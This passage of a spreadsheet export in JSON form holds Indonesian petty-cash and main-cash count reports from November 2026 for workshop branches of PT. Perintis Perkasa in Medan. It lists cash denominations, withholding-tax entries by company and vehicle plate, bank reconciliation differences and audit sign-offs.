"Rp1.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp37", "SEIRAMA LAJU", "B 1945 SZB", "30/10/2026", "2437/1026", "10.582", "17/11/2026"], ["", "", "", "Rp500", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "Rp38", "SUMBER TANI AGUNG", "BK 8426 YS", "15/12/2025", "1145/1125", "21.534", "5/1/2026"], ["", "", "", "Rp200", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "Rp39", "SUMBER TANI AGUNG", "BK 1627 HO", "8/9/2026", "0618/0926", "26.513", "30/10/2026"], ["", "", "", "Rp100", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "Rp40", "SUMBER TANI AGUNG RES", "BK 1862 DM", "12/12/2025", "0909/1225", "24.425", "8/1/2026"], ["", "", "", "Total", "", "", "Rp25.602.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp41", "SUMBER TANI AGUNG RES", "BK 1459 ADS", "15/12/2025", "1198/1225", "13.713", "08/01/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp42", "SUMBER TANI AGUNG RES", "BK 1743 ABH", "22/12/2025", "1804/1225", "27.304", "09/01/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp43", "SUMBER TANI AGUNG RES", "BK 1647 JO", "3/1/2026", "0107/0126", "42.260", "22/01/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp44", "SUMBER TANI AGUNG RES", "BK 1427 ABA", "07/01/2026", "0392/0126", "14.792", "02/02/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp45", "SUMBER TANI AGUNG RES", "BK 62 LC", "", "1989/0126", "5.051", "20/02/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp46", "SUMBER TANI AGUNG RES", "BK 1334 AEW", "", "1769/0126", "5.051", "20/02/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp47", "SUMBER TANI AGUNG RES", "BK 1647 JO", "16/02/2026", "1156/0226", "27.304", "25/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp48", "SUMBER TANI AGUNG RES", "BK 62 HI", "25/03/2026", "1851/0326", "26.429", "14/04/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp49", "SUMBER TANI AGUNG RES", "BK 1336 ABG", "27/03/2026", "2015/0326", "17.564", "23/04/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp50", "SUMBER TANI AGUNG RES", "BK 62 LC", "18/04/2026", "1400/0426", "5.051", "18/05/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp51", "SUMBER TANI AGUNG RES", "BK 8892 FV", "24/04/2026", "1875/0426", "20.962", "21/05/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp52", "SUMBER TANI AGUNG RES", "BK1950 DV", "25/04/2026", "1928/0426", "17.970", "21/05/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp53", "SUMBER TANI AGUNG RES", "BK 1950 DV", "28/04/2026", "2144/0426", "19.593", "21/05/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp54", "SUMBER TANI AGUNG RES", "BK 1647 JO", "02/05/2026", "0063/0526", "41.960", "29/05/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp55", "SUMBER TANI AGUNG RES", "BK 1358 ADH", "12/05/2026", "0798/0526", "29.950", "12/06/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp56", "SUMBER TANI AGUNG", "BK 1459 ADS", "20/06/2026", "2162/0626", "13.713", "20/07/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp57", "SUMBER TANI AGUNG RES", "BK 1662 DM", "14/07/2026", "0709/0726", "17.970", "10/08/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp58", "SUMBER TANI AGUNG RES", "BK 1427 ABA", "27/07/2026", "1826/0726", "12.674", "26/08/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp59", "SUMBER TANI AGUNG RES", "BK 8623 HG", "10/08/2026", "0670/0826", "8.488", "04/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp60", "SUMBER TANI AGUNG RES", "BK 62 LC", "18/08/2026", "1230/0826", "5.051", "24/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp61", "SUMBER TANI AGUNG RES", "BK 62 HI", "08/09/2026", "0626/0926", "35.183", "08/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp62", "SUMBER TANI AGUNG RES", "BK 1647 JO", "26/09/2026", "2106/0926", "32.250", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp63", "SUMBER TANI AGUNG RES", "BK 1459 ADS", "06/10/2026", "0338/1026", "18.331", "2/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp64", "SUMBER TANI AGUNG RES", "BK 8623 HG", "10/10/2026", "0641/1026", "5.772", "02/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp65", "SENTRAL SAWITA MULIA", "BK 1847 HP", "19/10/2026", "1481/1026", "23.094", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp66", "SUMATERA KARTINDO", "BK 1381 ABD", "3/11/2026", "0117/1126", "22.982", "17/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp67", "TASPEN PERSERO", "BK 1310 AAB", "23/09/2026", "1833/0926", "6.534", "22/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp68", "TASPEN PERSERO", "BK 1307 AAB", "07/10/2026", "0389/1026", "10.692", "22/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp69", "TOYOTA ASTRA MOTOR", "BK 1133 KKK", "23/07/2025", "2006/0725", "6.720", "9/3/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp70", "TOYOTA ASTRA MOTOR", "BK 1989 TAA", "28/07/2025", "2401/0725", "4.455", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp71", "TOYOTA ASTRA MOTOR", "BK 1708 CHU", "28/07/2025", "2402/0725", "4.455", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp72", "TOYOTA ASTRA MOTOR", "BK 997 MAT", "23/07/2025", "2007/0725", "6.720", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp73", "TOYOTA ASTRA MOTOR", "BK 1912 NS", "28/07/2025", "2400/0725", "4.455", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp74", "TOYOTA ASTRA MOTOR", "BK 8271 GT", "17/10/2025", "1325/1025", "20.877", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp75", "TOYOTA ASTRA MOTOR", "BK 8887 AT", "7/11/2025", "0524/1125", "20.877", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp76", "TOYOTA ASTRA MOTOR", "BK 8165 GW", "23/12/2026", "1966/1225", "21.958", "09/03/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp77", "TRANSPAC LOGISTICS", "BK 1899 KK", "25/6/2026", "2053/0626", "5.117", "25/06/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp78", "DITJEN BEA CUKAI", "BK 1761 J", "12/08/2026", "", "201.799", "12/08/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Grand Total", "", "", "", "", "1.688.626"]], "1911261900": [["BERITA ACARA"], [], ["Cash Opname di PT. Perintis Perkasa (H.Adam Malik) Per 19 November 2026"], [], ["No", "Description", "Saldo akhir di system", "Pengeluaran yang belum dicatat", "Saldo Buku", "Opname", "Selisih"], ["1", "Laporan Saldo Kas Besar (Kasir)", "1.000.000", "-", "1.000.000", "1.000.000", "-"], ["2", "Laporan Pengeluaran Kas Kecil", "12.236.886,00", "2.671.543,00", "9.565.343,00", "9.601.700,00", "36.357,00"], ["Total", "", "13.236.886", "2.671.543,00", "10.565.343", "10.601.700", "36.357,00"], [], ["3", "Laporan Penerimaan Kasir 17/11/2026", "18.715.936", "-", "18.715.936", "18.716.000", "64"], ["4", "Laporan Penitipan Harian 17/11/2026", "-", "-", "-", "-", "-"], ["5", "Laporan Penerimaan Kasir 18/11/2026", "6.781.669,00", "-", "6.781.669,00", "6.782.000,00", "331"], ["6", "Laporan Penitipan Harian 18/11/2026", "104.000,00", "-", "104.000,00", "104.000,00", "-"], ["Total", "", "25.601.605,00", "-", "25.601.605,00", "25.602.000,00", "395,00"], [], ["Laporan Kas Besar dan Rekening Bank :"], ["a", "Kas Besar", "25.601.605,00", "-", "25.601.605,00", "25.602.000,00", "395"], ["b", "BCA (022-163-1128)", "1.012.501.327,81", "-", "1.012.501.327,81", "1.020.863.158,81", "8.361.831,00"], ["c", "Permata (0400-1753-989)", "26.427.626,20", "-", "26.427.626,20", "81.638.081,20", "55.210.455,00"], ["d", "Mandiri (1050-0110-10281)", "189.575.982,97", "-", "189.575.982,97", "192.050.982,97", "2.475.000,00"], ["Total", "", "1.254.106.541,98", "-", "1.254.106.541,98", "1.320.154.222,98", "66.047.681,00"], ["Per 19/11/2026 10.58"], [], ["No.", "Note :"], ["1", "Total lebih Rp 36.357 karena pembulatan"], ["2", "Total pengeluaran yang belum dicatat Rp 2.671.543 (PPH 23 Rp 1.688.626, Pisang & Bunga Datuk Rp 42.000, PPH 23 Kamindo Anugrah Perkasa Rp 40.917, Tagih Derek Flamboyan BK 8567 FP Rp 300.000, Tagih Derek Gagak Hitam BK 8567 FP Rp 300.000, BBM BK 1411 JAS (M Nur Syahputra) Rp 300.000)"], ["3", "Total lebih Rp 64 karena pembulatan"], ["5", "Total lebih Rp 331 karena pembulatan"], ["a", "Total lebih Rp 395 karena pembulatan"], ["b", "Total transfer yang belum diinput Rp 8.361.831 (07/11/2026 Rp 688.000 a/n Masykur, 10/11/2026 Rp 360.000 a/n Dewi Artika, 11/11/2026 Rp 536.000 a/n Wanda Azurisyah Pu, 13/11/2026 Rp 1.094.400 a/n Argus, 13/11/2026 Rp 865.000 a/n David Agustinus, 16/11/2026 Rp 85.000 a/n Harry Dinata, 17/11/2026 Rp 1.150.076 a/n Witri Wahyudi, 18/11/2026 Rp 2.718.355 a/n PT Toyota Astra Motor, 18/11/2026 Rp 865.000 a/n Cynthia)"], ["c", "Total transaksi belum approve di bank Rp 55.210.455 (By.Admin PT.TAF (DA 1 Lembar) Rp 80.311, Pembelian Parts (DA 1 lembar) Rp 53.293.982, PPh 23 Claim SBE TAM Rp 1.834.162, By.Adm Mutasi PPh 23 Rp 2.000)"], ["d", "Total transfer yang belum diinput Rp 2.475.000 (14/11/2026 Rp 865.000 a/n Akhirulansor Siregarse, 15/11/2026 Rp 780.000 a/n B S Nasution, 17/11/2026 Rp 830.000 a/n Robert Pangaribuan)"], [], ["Demikian berita acara ini dibuat dengan keadaan yang sebenarnya dan dapat dipergunakan sebagai mana mestinya."], [], ["Medan, 19 November 2026"], [], ["", "Diperiksa Oleh :", "", "Disetujui Oleh :", "", "Petugas Admin :"], [], ["", "Rudi", "Harisun", "Muhammad Ridhowan", "Linda", "Friederich Iaquinta", "Branden Lee"], ["", "(Internal Audit)", "(Internal Audit)", "(Kepala Bengkel)", "(Kepala Administrasi)", "(Administrasi)", "(Kasir)"]], "1380523279": [["PENGELUARAN KAS KECIL", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "GR Flamboyan"], ["Pengeluaran yang belum dicatat", "", "", "PECAHAN KAS KECIL", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "PPh 23"], ["Keterangan", "Jumlah", "", "Pecahan", "", "Lembar", "Total", "", "Tgl", "Sudah Setor Bank", "Ket Bank", "", "No", "Tgl", "Nama", "Jumlah (Rp)", "Keterangan", "Bank", "", "No", "Nama", "Nominal", "Tgl LPK"], ["PPh 23", "Rp62.087", "", "Rp100.000", "x", "80", "Rp8.000.000", "", "", "", "", "", "1", "10/11/2026", "Jelitawati Sinaga", "Rp10.000.000", "Transfer Belum Input", "BCA (0227238988)", "", "1", "PT.TUNAS RIDEAN", "4.200", "21/04/2026"], ["E-Toll BK 8816 GR", "Rp4.500", "", "Rp50.000", "x", "41", "Rp2.050.000", "", "", "", "", "", "2", "11/11/2026", "Jelitawati Sinaga", "Rp10.000.000", "Transfer Belum Input", "BCA (0227238988)", "", "2", "PT.AGUNG AUTOMALL", "4.200", "08/06/2026"], ["Kasbon DVR CCTV", "Rp200.000", "", "Rp20.000", "x", "1", "Rp20.000", "", "", "", "", "", "3", "11/11/2026", "Desi Puspita Sari", "Rp5.000.000", "Transfer Belum Input", "BCA (0227238988)", "", "3", "PT.DELTAMAS", "12.600", "02/09/2026"], ["Babat Rumput Bengkel", "Rp90.000", "", "Rp10.000", "x", "126", "Rp1.260.000", "", "", "", "", "", "4", "11/11/2026", "Debby Purnawi Br", "Rp2.000.000", "Transfer Belum Input", "BCA (0227238988)", "", "4", "PT.DELTAMAS", "8.400", "01/10/2026"], ["Jasa Perbaikan Engsel Pintu Kaca 2 Unit", "Rp200.000", "", "Rp5.000", "x", "293", "Rp1.465.000", "", "", "", "", "", "5", "11/11/2026", "Sampehottua Saruks", "Rp5.000.000", "Transfer Belum Input", "BCA (0227238988)", "", "3", "PT.SEJAHTERA KHATULISTIWA PERK", "7.970", "24/10/2026"], ["Total", "Rp556.587", "", "Rp2.000", "x", "227", "Rp454.000", "", "", "", "", "", "6", "", "", "", "", "", "", "4", "PT.DELTAMAS", "4.200", "06/11/2026"], ["", "", "", "Rp1.000", "x", "29", "Rp29.000", "", "", "", "", "", "7", "", "", "", "", "", "", "5", "YAYASAN FONDASI HIDUP", "20.517", "09/11/2026"], ["", "", "", "Rp500", "x", "53", "Rp26.500", "", "", "", "", "", "8", "", "", "", "", "", "", "Grand Total", "", "62.087"], ["", "", "", "Rp200", "x", "120", "Rp24.000"], ["", "", "", "Rp100", "x", "33", "Rp3.300"], ["", "", "", "Total", "", "", "Rp13.331.800"], [], ["", "", "", "PECAHAN KAS BESAR"], ["", "", "", "Pecahan", "", "Lembar", "Total"], ["", "", "", "Rp100.000", "x", "99", "Rp9.900.000"], ["", "", "", "Rp50.000", "x", "0", "Rp0"], ["", "", "", "Rp20.000", "x", "0", "Rp0"], ["", "", "", "Rp10.000", "x", "0", "Rp0"], ["", "", "", "Rp5.000", "x", "0", "Rp0"], ["", "", "", "Rp2.000", "x", "0", "Rp0"], ["", "", "", "Rp1.000", "x", "1", "Rp1.000"], ["", "", "", "Rp500", "x", "0", "Rp0"], ["", "", "", "Rp200", "x", "1", "Rp200"], ["", "", "", "Rp100", "x", "2", "Rp200"], ["", "", "", "Total", "", "", "Rp9.901.400"]], "1042939181": [["BERITA ACARA"], [], ["Cash Opname di PT. Perintis Perkasa (Flamboyan) GR Per 17 November 2026"], [], ["No.", "Description", "Saldo Akhir di System", "Pengeluaran Yang Belum Dicatat", "Saldo Buku", "Opname", "Selisih"], ["1", "Laporan Pengeluaran Kas Kecil", "12.688.500", "556.587", "12.131.913", "13.331.800", "1.199.887,00"], ["Total", "", "12.688.500", "556.587", "12.131.913", "13.331.800", "1.199.887,00"], [], ["2", "Laporan Penerimaan Kasir 16/11/2026", "9.901.373", "-", "9.901.373", "9.901.400", "27"], ["3", "Laporan Penitipan Harian 16/11/2026", "-", "-", "-", "-", "-"], ["Total", "", "9.901.373", "-", "9.901.373", "9.901.400", "27"], [], ["Laporan Kas Besar dan Rekening Koran Bank :"], ["a", "Kas Besar", "9.901.373,00", "-", "9.901.373,00", "9.901.400,00", "27"], ["b", "BCA (022-7568-988)", "219.838.608,83", "-", "219.838.608,83", "223.302.608,83", "3.464.000,00"], ["Total", "", "229.739.981,83", "-", "229.739.981,83", "233.204.008,83", "3.464.027,00"], ["Per 17/11/2026 09.58"], [], ["No.", "Note :"], ["1", "Total lebih Rp 1.199.887 (Rp 1.132.000 karena uang jaminan customer tidak bawa buku service BL 1424 UU customer a/n Ridwan (Avanza), Rp 67.887 karena pembulatan)"], ["1", "Total pengeluaran yang belum dicatat Rp 556.587 (PPh 23 Rp 62.087, E-Toll BK 8816 GR Rp 4.500, Kasbon DVR CCTV Rp 200.000, Babat Rumput Bengkel Rp 90.000, Jasa Perbaikan Engsel Pintu Kaca 2 Unit Rp 200.000)"], ["2", "Total lebih Rp 27 karena pembulatan"], ["a", "Total lebih Rp 27 karena pembulatan"], ["b", "Total transfer belum diinput Rp 3.464.000 (17/11/2026 Rp 725.000 a/n Siti D Evalina Br dan 17/11/2026 Rp 2.739.000 a/n Risky Yulanda)"], [], ["Demikian berita acara ini dibuat dengan keadaan yang sebenarnya dan dapat dipergunakan sebagai mana mestinya."], [], ["Medan, 17 November 2026"], [], ["", "Diperiksa Oleh :", "", "Disetujui Oleh :", "", "Diketahui Oleh :"], [], ["", "Rudi", "Harisun", "Hardi", "Hendra Setiawan", "Refan Rianto"], ["", "(Internal Audit)", "(Internal Audit)", "(Kepala Bengkel)", "(Kepala Administrasi)", "(Kasir)"]], "1456749754": [["PENGELUARAN KAS KECIL", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "BP Flamboyan"], ["Pengeluaran yang belum dicatat", "", "", "PECAHAN KAS KECIL", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "PPh 23"], ["Keterangan", "Jumlah", "", "Pecahan", "", "Lembar", "Total", "", "Tgl", "Sudah Setor Bank", "Ket Bank", "", "No", "Tgl", "Nama", "Jumlah (Rp)", "Keterangan", "Bank", "", "No", "Nama", "No Polisi", "Nominal", "Tgl Transfer"], ["PPh 23", "Rp9.229.109", "", "Rp100.000", "x", "27", "Rp2.700.000", "", "01/12/2026", "Rp50.000", "BCA", "", "1", "9/11/2026", "Asuransi AAB", "Rp2.910.100", "Transfer Belum Input", "BCA (0227678988)", "", "1", "PT ASURANSI ASTRA BUANA", "2 LBR", "79.344", "07/10/2026"], ["Total", "Rp9.229.109", "", "Rp50.000", "x", "31", "Rp1.550.000", "", "", "", "", "", "2", "11/11/2026", "Asuransi ABDA", "Rp7.618.511", "Transfer Belum Input", "BCA (0227678988)", "", "2", "PT ASURANSI ASTRA BUANA", "7 LBR", "275.858", "08/10/2026"], ["", "", "", "Rp20.000", "x", "1", "Rp20.000", "", "", "", "", "", "3", "11/11/2026", "Asuransi AAB", "Rp1.524.562", "Transfer Belum Input", "BCA (0227678988)", "", "3", "PT ASURANSI ASTRA BUANA", "13 LBR", "507.190", "08/10/2026"], ["", "", "", "Rp10.000", "x", "16", "Rp160.000", "", "", "", "", "", "4", "13/11/2026", "Asuransi Umum Mega", "Rp76.889.532", "Transfer Belum Input", "BCA (0227678988)", "", "4", "PT ASURANSI ASTRA BUANA", "1 LBR", "38.103", "09/10/2026"], ["", "", "", "Rp5.000", "x", "62", "Rp310.000", "", "", "", "", "", "5", "16/11/2026", "Rifqi Aulia Tanjung", "Rp300.000", "Transfer Belum Input", "BCA (0227678988)", "", "5", "PT ASURANSI ASTRA BUANA", "1 LBR", "15.466", "12/10/2026"], ["", "", "", "Rp2.000", "x", "63", "Rp126.000", "", "", "", "", "", "6", "16/11/2026", "Asuransi Umum Mega", "Rp174.943.765", "Transfer Belum Input", "BCA (0227678988)", "", "6", "PT ASURANSI ASTRA BUANA", "1 LBR", "27.733", "16/10/2026"], ["", "", "", "Rp1.000", "x", "13", "Rp13.000", "", "", "", "", "", "7", "16/11/2026", "Rivaldo Perpulunge", "Rp600.000", "Transfer Belum Input", "BCA (0227678988)", "", "7", "PT ASURANSI ASTRA BUANA", "3 LBR", "121.674", "21/10/2026"], ["", "", "", "Rp500", "x", "1", "Rp500", "", "", "", "", "", "8", "16/11/2026", "Muhammad Khoir Alh", "Rp669.449", "Transfer Belum Input", "BCA (0227678988)", "", "8", "PT ASURANSI ASTRA BUANA", "3 LBR", "183.105", "29/10/2026"], ["", "", "", "Rp200", "x", "22", "Rp4.400", "", "", "", "", "", "9", "16/11/2026", "Ancelina Hutabarat", "732.456", "Transfer Belum Input", "BCA (0227678988)", "", "9", "PT ASURANSI ASTRA BUANA", "7 LBR", "236.734", "29/10/2026"], ["", "", "", "Rp100", "x", "5", "Rp500", "", "", "", "", "", "", "", "", "", "", "", "", "10", "PT ASURANSI ASTRA BUANA", "12 LBR", "678.791", "30/10/2026"], ["", "", "", "Total", "", "", "Rp4.884.400", "", "", "", "", "", "", "", "", "", "", "", "", "11", "PT ASURANSI ASTRA BUANA", "2 LBR", "99.221", "3/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "12", "PT ASURANSI ASTRA BUANA", "7 LBR", "265.113", "05/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "13", "PT ASURANSI ASTRA BUANA", "9 LBR", "256.938", "06/11/2026"], ["", "", "", "PECAHAN KAS BESAR", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "14", "PT ASURANSI ABDA", "BK 1219 AGH", "110.571", "06/10/2026"], ["", "", "", "Pecahan", "", "Lembar", "Total", "", "", "", "", "", "", "", "", "", "", "", "", "15", "PT ASURANSI ABDA", "BK 1281 MAK", "57.287", "06/10/2026"], ["", "", "", "Rp100.000", "x", "4", "Rp400.000", "", "", "", "", "", "", "", "", "", "", "", "", "16", "PT ASURANSI ABDA", "BK 1446 AED", "172.491", "06/10/2026"], ["", "", "", "Rp50.000", "x", "1", "Rp50.000", "", "", "", "", "", "", "", "", "", "", "", "", "17", "PT ASURANSI ABDA", "BK 777 DEV", "37.400", "06/10/2026"], ["", "", "", "Rp20.000", "x", "1", "Rp20.000", "", "", "", "", "", "", "", "", "", "", "", "", "18", "PT ASURANSI ABDA", "BK 1966 AGV", "37.189", "06/10/2026"], ["", "", "", "Rp10.000", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "19", "PT ASURANSI ABDA", "BK 1978 XAB", "83.634", "06/10/2026"], ["", "", "", "Rp5.000", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "20", "PT ASURANSI ABDA", "BK 1534 AGW", "14.076", "06/10/2026"], ["", "", "", "Rp2.000", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "21", "PT ASURANSI ABDA", "BK 1089 AFH", "92.082", "06/10/2026"], ["", "", "", "Rp1.000", "x", "1", "Rp1.000", "", "", "", "", "", "", "", "", "", "", "", "", "22", "PT ASURANSI ABDA", "BK 1325 AEU", "78.203", "06/10/2026"], ["", "", "", "Rp500", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "23", "PT ASURANSI ABDA", "BK 176 JAI", "25.500", "09/10/2026"], ["", "", "", "Rp200", "x", "1", "Rp200", "", "", "", "", "", "", "", "", "", "", "", "", "24", "PT ASURANSI ABDA", "BK 1672 ADR", "26.164", "09/10/2026"], ["", "", "", "Rp100", "x", "1", "Rp100", "", "", "", "", "", "", "", "", "", "", "", "", "25", "PT ASURANSI ABDA", "BK 1070 AGM", "100.994", "16/10/2026"], ["", "", "", "Total", "", "", "Rp471.300", "", "", "", "", "", "", "", "", "", "", "", "", "26", "PT ASURANSI ABDA", "BK 1283 AGE", "66.572", "16/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "27", "PT ASURANSI ABDA", "BK 1802 RAC", "5.228", "14/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "28", "PT ASURANSI ABDA", "BK 1563 AGO", "17.476", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "29", "PT ASURANSI ABDA", "BK 1127 AFE", "50.773", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "30", "PT ASURANSI ABDA", "BK 1660 ADH", "156.544", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "31", "PT ASURANSI ABDA", "BK 1261 RAD", "49.963", "4/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "32", "PT ASURANSI ABDA", "BK 7480 LON", "5.327", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "33", "PT ASURANSI ABDA", "BK 1979 KEN", "170.925", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "34", "PT ASURANSI ABDA", "BK 1672 ADR", "22.117", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "35", "PT ASURANSI ABDA", "BK 7989 WAC", "338", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "36", "PT ASURANSI ABDA", "BK 1070 AGM", "29.750", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "37", "PT ASURANSI ABDA", "BK 1083 MAH", "3.407", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "38", "PT ASURANSI ABDA", "BK 1639 SAD", "58.106", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "39", "PT ASURANSI ABDA", "BK 1472 XAG", "35.411", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "40", "PT ASURANSI ABDA", "BK 1150 AGS", "32.164", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "41", "PT ASURANSI ABDA", "BK 1381 VAJ", "38.590", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "42", "PT ASURANSI ABDA", "BK 1855 AGT", "7.038", "04/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "43", "ASURANSI ZURICH", "BK 1208 KME", "125.938", "06/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "44", "ASURANSI ZURICH", "BK 1387 AGT", "57.886", "03/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "45", "ASURANSI ZURICH", "BK 1237 XAG", "14.687", "03/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "46", "ASURANSI ZURICH", "BK 1112 AQU", "59.814", "03/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "47", "ASURANSI MSIG", "BK 1247 AGM", "12.949", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "48", "ASURANSI MSIG", "BK 1788 RNI", "58.322", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "49", "ASURANSI MSIG", "BK 248", "17.029", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "50", "ASURANSI MSIG", "BK 1289 LUC", "111.965", "20/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "51", "ASURANSI MSIG", "BK 1435 AGD", "45.978", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "52", "ASURANSI MSIG", "BK 1898 JJP", "9.366", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "53", "ASURANSI MSIG", "BK 1247 AGM", "35.761", "4/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "54", "ASURANSI MSIG", "BK 253", "15.540", "06/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "55", "ASURANSI MSIG", "BK 251", "18.093", "06/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "56", "ASURANSI MSIG", "BK 1756 AGN", "30.642", "11/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "57", "ASURANSI MEGA", "BK 1720 LU", "164.972", "5/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "58", "ASURANSI MEGA", "BK 1099 AFO", "66.689", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "59", "ASURANSI MEGA", "BK 1415 AFT", "13.197", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "60", "ASURANSI MEGA", "BK 1649 ACJ", "9.371", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", 